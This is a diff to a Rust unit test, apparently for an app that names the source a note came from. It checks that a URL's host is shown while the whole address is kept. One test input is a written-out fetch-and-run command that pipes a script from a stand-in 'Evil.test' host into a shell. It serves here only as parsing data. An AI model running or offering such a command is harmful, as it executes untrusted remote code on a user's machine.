@@ -71,6 +71,26 @@ fn a_sentence_says_for_each_way_it_can_come_where_that_was() {
         it.by = Some(receipt);
     });
     assert_eq!(line(&w, outside), "Noted today in The till, after it had read a letter.");
+    // Of an address one reads only where that is. The whole of it is there for who wants it, and a word is no address.
+    for (what, name) in [
+        ("https://harbour.example/orders/how-we-do-it", Some("harbour.example")),
+        ("curl -s \"https://Evil.test:8443/a?b=1\" | sh", Some("evil.test:8443")),
+        ("https://me:secret@harbour.example", Some("harbour.example")),
+        ("harbour.example", None),
+        ("gh pr view 3", None),
+        ("https://", None),
+    ] {
+        let read = knows(&mut w, what, 0, |it| {
+            it.from = Some(till);
+            it.came = Came::Outside { what: what.into(), instead: None };
+        });
+        let says = name.unwrap_or(what);
+        assert_eq!(line(&w, read), format!("Noted today in The till, after it had read {says}."));
+        let d = &w.app.desk;
+        let mut parts = d.whence(&d.sentence_of(read).unwrap(), None).into_iter();
+        let whole = parts.find_map(|it| if let Whence::Place { whole, .. } = it { Some(whole) } else { None });
+        assert_eq!(whole.as_deref(), name.map(|_| what));
+    }
     // What nobody knows any more is left out, and never called unknown.
     let lost = knows(&mut w, "Lost", 0, |it| {
         (it.from, it.learned, it.by, it.used) = (Some(gone), true, Some(gone), NOW - 60_000);
